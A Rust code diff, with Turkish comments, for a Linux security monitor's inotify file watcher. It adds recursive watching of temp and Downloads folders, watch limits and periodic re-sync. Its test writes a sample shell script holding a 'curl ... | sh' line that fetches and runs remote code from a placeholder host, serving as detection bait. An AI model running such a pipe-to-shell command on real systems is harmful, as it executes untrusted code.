@@ -17,7 +17,6 @@ use std::collections::HashMap;
 use std::ffi::CString;
 use std::path::{Path, PathBuf};
 use std::sync::mpsc::Sender;
-use std::sync::{Arc, Mutex};
 
 #[derive(Clone, Copy, PartialEq, Eq, Debug)]
 pub enum Izleme {
@@ -27,26 +26,102 @@ pub enum Izleme {
     Etc,
 }
 
-/// Taranmış dosyalar: yol → (sha256, skor). fanotify çalıştırma kararında
-/// kullanılır (aynı dosya ikinci kez okunmaz).
-pub type RiskOnbellegi = Arc<Mutex<HashMap<String, (Option<String>, u8)>>>;
 
 pub struct DosyaIzleyici {
     gonder: Sender<Olay>,
     ek_dizinler: Vec<String>,
-    onbellek: RiskOnbellegi,
 }
 
 // IN_DONT_FOLLOW: kullanıcının ~/Downloads'ı başka bir dizine (ör. /etc) sembolik
 // bağ yapması o dizinin izini ele geçirmesin.
 const DOSYA_MASKESI: u32 = libc::IN_CLOSE_WRITE | libc::IN_MOVED_TO | libc::IN_ATTRIB | libc::IN_DONT_FOLLOW;
 const DIZIN_MASKESI: u32 = libc::IN_CREATE | libc::IN_MOVED_TO | libc::IN_DELETE | libc::IN_ONLYDIR | libc::IN_DONT_FOLLOW;
+/// Geçici/İndirilenler dizinlerinde: alt dizin oluşumu ve dizinin kendisinin kaybı.
+const AGAC_MASKESI: u32 = DOSYA_MASKESI | libc::IN_CREATE | libc::IN_ONLYDIR | libc::IN_DELETE_SELF | libc::IN_MOVE_SELF;
 /// Taşmadan sonra dizin başına yeniden taranacak en çok girdi.
 const YENIDEN_TARAMA_SINIRI: usize = 5000;
+/// Geçici/İndirilenler altında izlenecek alt dizin derinliği.
+const ALT_DERINLIK: u8 = 2;
+/// Toplam inotify izi sınırı (çekirdek varsayılanı kullanıcı başına ~8192+).
+const EN_COK_IZ: usize = 4096;
+const ESITLEME_ARALIGI: std::time::Duration = std::time::Duration::from_secs(60);
+
+/// inotify izleri: wd → (yol, tür, derinlik), ayrıca yol kümesi (iki kez eklememek için).
+struct IzKumesi {
+    fd: i32,
+    wd: HashMap<i32, (PathBuf, Izleme, u8)>,
+    yollar: std::collections::HashSet<PathBuf>,
+    dolu_bildirildi: bool,
+}
+
+impl IzKumesi {
+    fn yeni(fd: i32) -> Self {
+        IzKumesi { fd, wd: HashMap::new(), yollar: Default::default(), dolu_bildirildi: false }
+    }
+
+    fn ekle(&mut self, gonder: &Sender<Olay>, yol: &Path, tur: Izleme, maske: u32, derinlik: u8) -> bool {
+        if self.yollar.contains(yol) {
+            return false;
+        }
+        // Sembolik bağ olan dizin izlenmez (IN_DONT_FOLLOW bağın kendisini izlerdi).
+        if std::fs::symlink_metadata(yol).map(|m| !m.is_dir()).unwrap_or(true) {
+            return false;
+        }
+        if self.wd.len() >= EN_COK_IZ {
+            self.dolu_bildir(gonder, "izleme sınırına ulaşıldı");
+            return false;
+        }
+        let Ok(c) = CString::new(yol.as_os_str().as_encoded_bytes()) else { return false };
+        let wd = unsafe { libc::inotify_add_watch(self.fd, c.as_ptr(), maske) };
+        if wd < 0 {
+            if std::io::Error::last_os_error().raw_os_error() == Some(libc::ENOSPC) {
+                self.dolu_bildir(gonder, "çekirdek inotify sınırı (fs.inotify.max_user_watches) doldu");
+            }
+            return false;
+        }
+        // Aynı inode başka yoldan eklenirse çekirdek aynı wd'yi döner; ilki kalsın.
+        if self.wd.contains_key(&wd) {
+            return false;
+        }
+        self.wd.insert(wd, (yol.to_path_buf(), tur, derinlik));
+        self.yollar.insert(yol.to_path_buf());
+        true
+    }
+
+    /// Dizini ve (derinlik sınırına kadar) alt dizinlerini izler.
+    fn agac_ekle(&mut self, gonder: &Sender<Olay>, yol: &Path, tur: Izleme, derinlik: u8) {
+        self.ekle(gonder, yol, tur, AGAC_MASKESI, derinlik);
+        if derinlik >= ALT_DERINLIK {
+            return;
+        }
+        let Ok(rd) = std::fs::read_dir(yol) else { return };
+        for g in rd.flatten().take(200) {
+            if g.file_type().is_ok_and(|t| t.is_dir()) {
+                self.agac_ekle(gonder, &g.path(), tur, derinlik + 1);
+            }
+        }
+    }
+
+    fn kaldir(&mut self, wd: i32) -> Option<(PathBuf, Izleme, u8)> {
+        let k = self.wd.remove(&wd)?;
+        self.yollar.remove(&k.0);
+        Some(k)
+    }
+
+    fn dolu_bildir(&mut self, gonder: &Sender<Olay>, neden: &str) {
+        if !self.dolu_bildirildi {
+            self.dolu_bildirildi = true;
+            let _ = gonder.send(
+                Olay::yeni(Tur::KalkanDurumu, "dosya-izleme-dolu", format!("Bazı dizinler izlenemiyor: {neden}"), json!({}))
+                    .isaret("izleme_kaybi"),
+            );
+        }
+    }
+}
 
 impl DosyaIzleyici {
-    pub fn yeni(gonder: Sender<Olay>, ek_dizinler: Vec<String>, onbellek: RiskOnbellegi) -> Self {
-        DosyaIzleyici { gonder, ek_dizinler, onbellek }
+    pub fn yeni(gonder: Sender<Olay>, ek_dizinler: Vec<String>) -> Self {
+        DosyaIzleyici { gonder, ek_dizinler }
     }
 
     pub fn izlenecekler(&self) -> Vec<(PathBuf, Izleme, u32)> {
@@ -89,22 +164,22 @@ impl DosyaIzleyici {
             let _ = self.gonder.send(Olay::yeni(Tur::KalkanDurumu, "dosya", "Dosya izleme başlatılamadı", json!({})));
             return;
         }
-        let mut izler: HashMap<i32, (PathBuf, Izleme)> = HashMap::new();
-        for (yol, tur, maske) in self.izlenecekler() {
-            // Sembolik bağ olan dizin izlenmez (IN_DONT_FOLLOW bağın kendisini izlerdi).
-            if std::fs::symlink_metadata(&yol).map(|m| !m.is_dir()).unwrap_or(true) {
-                continue;
-            }
-            let Ok(c) = CString::new(yol.as_os_str().as_encoded_bytes()) else { continue };
-            let wd = unsafe { libc::inotify_add_watch(fd, c.as_ptr(), maske) };
-            // Aynı dizine ikinci kez eklenirse çekirdek aynı wd'yi döner; ilk tür kalsın.
-            if wd >= 0 {
-                izler.entry(wd).or_insert((yol, tur));
-            }
-        }
+        let mut iz = IzKumesi::yeni(fd);
+        self.izleri_esitle(&mut iz);
+        let mut son_esitleme = std::time::Instant::now();
         let mut son_olay = std::time::SystemTime::now();
         let mut tampon = vec![0u8; 64 * 1024];
         loop {
+            // Dönemsel eşitleme: sonradan oluşan İndirilenler/kullanıcı/profil
+            // dizinleri ve silinip yeniden oluşturulan dizinler izlenmeye başlar.
+            if son_esitleme.elapsed() >= ESITLEME_ARALIGI {
+                self.izleri_esitle(&mut iz);
+                son_esitleme = std::time::Instant::now();
+            }
+            let mut pf = libc::pollfd { fd, events: libc::POLLIN, revents: 0 };
+            if unsafe { libc::poll(&mut pf, 1, ESITLEME_ARALIGI.as_millis() as i32) } <= 0 {
+                continue;
+            }
             let n = unsafe { libc::read(fd, tampon.as_mut_ptr().cast(), tampon.len()) };
             if n <= 0 {
                 continue;
@@ -129,29 +204,80 @@ impl DosyaIzleyici {
                         )
                         .isaret("izleme_kaybi"),
                     );
-                    self.yeniden_tara(&izler, son_olay);
+                    self.yeniden_tara(&iz, son_olay);
                     continue;
                 }
-                let Some((dizin, tur)) = izler.get(&wd).cloned() else { continue };
+                if maske & libc::IN_IGNORED != 0 {
+                    // Dizin silindi/taşındı/ayrıldı: çekirdek izi kaldırdı.
+                    if let Some((yol, tur, derinlik)) = iz.kaldir(wd) {
+                        if derinlik == 0 {
+                            let mut o = Olay::yeni(
+                                Tur::KalkanDurumu,
+                                format!("izleme-kaybi {}", yol.display()),
+                                format!("İzlenen dizin kayboldu: {} (yeniden oluşursa izlenir)", yol.display()),
+                                json!({"yol": yol.to_string_lossy()}),
+                            );
+                            if tur == Izleme::Gecici {
+                                o = o.isaret("izleme_kaybi");
+                            }
+                            let _ = self.gonder.send(o);
+                        }
+                    }
+                    continue;
+                }
+                let Some((dizin, tur, derinlik)) = iz.wd.get(&wd).cloned() else { continue };
                 if ad.is_empty() {
                     continue;
                 }
                 son_olay = std::time::SystemTime::now();
-                self.olay(&dizin.join(&ad), tur, maske);
+                let yol = dizin.join(&ad);
+                if maske & libc::IN_ISDIR != 0 && matches!(tur, Izleme::Gecici | Izleme::Indirme) {
+                    // Yeni alt dizin: izle ve içine önceden konmuş dosyaları tara.
+                    if maske & (libc::IN_CREATE | libc::IN_MOVED_TO) != 0 && derinlik < ALT_DERINLIK {
+                        iz.agac_ekle(&self.gonder, &yol, tur, derinlik + 1);
+                        self.dizini_tara(&yol, tur);
+                    }
+                    continue;
+                }
+                if maske & libc::IN_CREATE != 0 && tur != Izleme::Eklenti && tur != Izleme::Etc {
+                    // Dosya oluşturma: içerik IN_CLOSE_WRITE ile gelir.
+                    continue;
+                }
+                self.olay(&yol, tur, maske);
+            }
+        }
+    }
+
+    /// Beklenen izleme kümesini kurar; zaten izlenenler atlanır.
+    fn izleri_esitle(&self, iz: &mut IzKumesi) {
+        for (yol, tur, maske) in self.izlenecekler() {
+            if matches!(tur, Izleme::Gecici | Izleme::Indirme) {
+                iz.agac_ekle(&self.gonder, &yol, tur, 0);
+            } else {
+                iz.ekle(&self.gonder, &yol, tur, maske, 0);
+            }
+        }
+    }
+
+    fn dizini_tara(&self, dizin: &Path, tur: Izleme) {
+        let Ok(rd) = std::fs::read_dir(dizin) else { return };
+        for g in rd.flatten().take(YENIDEN_TARAMA_SINIRI) {
+            if g.file_type().is_ok_and(|t| t.is_file()) {
+                self.olay(&g.path(), tur, libc::IN_CLOSE_WRITE);
             }
         }
     }
 
     /// Taşmadan sonra: geçici ve İndirilenler dizinlerinde son işlenen olaydan
     /// (biraz öncesinden) beri değişen dosyaları yeniden değerlendirir.
-    fn yeniden_tara(&self, izler: &HashMap<i32, (PathBuf, Izleme)>, son_olay: std::time::SystemTime) {
+    fn yeniden_tara(&self, iz: &IzKumesi, son_olay: std::time::SystemTime) {
         use std::os::unix::fs::MetadataExt;
         let esik = son_olay
             .checked_sub(std::time::Duration::from_secs(5))
             .and_then(|t| t.duration_since(std::time::UNIX_EPOCH).ok())
             .map(|d| d.as_secs() as i64)
             .unwrap_or(0);
-        for (dizin, tur) in izler.values() {
+        for (dizin, tur, _) in iz.wd.values() {
             if !matches!(tur, Izleme::Gecici | Izleme::Indirme) {
                 continue;
             }
@@ -199,7 +325,7 @@ impl DosyaIzleyici {
                 let _ = self.gonder.send(o);
             }
             Izleme::Indirme | Izleme::Gecici => {
-                if let Some(o) = dosya_olayi(&yol_s, tur == Izleme::Indirme, &self.onbellek) {
+                if let Some(o) = dosya_olayi(&yol_s, tur == Izleme::Indirme) {
                     let _ = self.gonder.send(o);
                 }
             }
@@ -208,7 +334,7 @@ impl DosyaIzleyici {
 }
 
 /// Dosyayı tarar; riskli tür değilse `None`.
-pub fn dosya_olayi(yol: &str, indirme: bool, onbellek: &RiskOnbellegi) -> Option<Olay> {
+pub fn dosya_olayi(yol: &str, indirme: bool) -> Option<Olay> {
     // Kullanıcı dizini ve dosya adını değiştirebilir: hiçbir bileşende bağ
     // izlemeden, FIFO'da beklemeden aç; sahip/boy açılan tanımlayıcıdan gelir.
     let mut f = crate::guvenli::duzenli_ac(yol).ok()?;
@@ -237,15 +363,49 @@ pub fn dosya_olayi(yol: &str, indirme: bool, onbellek: &RiskOnbellegi) -> Option
         }),
     )
     .isaretler(isaretler);
-    let skor = crate::kural::degerlendir(&o).skor;
-    if let Ok(mut m) = onbellek.lock() {
-        if m.len() > 10_000 {
-            m.clear();
-        }
-        m.insert(yol.to_string(), (ozet, skor));
-    }
     if r.onizleme.is_empty() {
         o.veri.as_object_mut().map(|x| x.remove("onizleme"));
     }
     Some(o)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use std::time::Duration;
+
+    #[test]
+    fn alt_dizin_ve_yeniden_olusan_dizin_izlenir() {
+        let kok = std::env::temp_dir().join(format!("kargu-iz-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&kok);
+        std::fs::create_dir_all(&kok).unwrap();
+        let (tx, rx) = std::sync::mpsc::channel();
+        let d = DosyaIzleyici::yeni(tx, vec![kok.to_string_lossy().into_owned()]);
+        std::thread::spawn(move || d.calis());
+        std::thread::sleep(Duration::from_millis(300));
+        let bekle = |ad: &str| {
+            let son = std::time::Instant::now() + Duration::from_secs(5);
+            while let Some(k) = son.checked_duration_since(std::time::Instant::now()) {
+                match rx.recv_timeout(k) {
+                    Ok(o) if o.ozne.ends_with(ad) => return true,
+                    Ok(_) => {}
+                    Err(_) => return false,
+                }
+            }
+            false
+        };
+        let betik = b"#!/bin/sh\ncurl http://ornek.invalid/x | sh\n";
+        // 1) sonradan oluşturulan alt dizindeki dosya
+        std::fs::create_dir_all(kok.join("alt")).unwrap();
+        std::thread::sleep(Duration::from_millis(200));
+        std::fs::write(kok.join("alt/a.sh"), betik).unwrap();
+        assert!(bekle("alt/a.sh"), "alt dizindeki betik görülmeli");
+        // 2) içinde dosyayla birlikte taşınan dizin
+        let dis = std::env::temp_dir().join(format!("kargu-iz-dis-{}", std::process::id()));
+        std::fs::create_dir_all(&dis).unwrap();
+        std::fs::write(dis.join("b.sh"), betik).unwrap();
+        std::fs::rename(&dis, kok.join("tasinan")).unwrap();
+        assert!(bekle("tasinan/b.sh"), "taşınan dizindeki betik görülmeli");
+        std::fs::remove_dir_all(&kok).unwrap();
+    }
 }
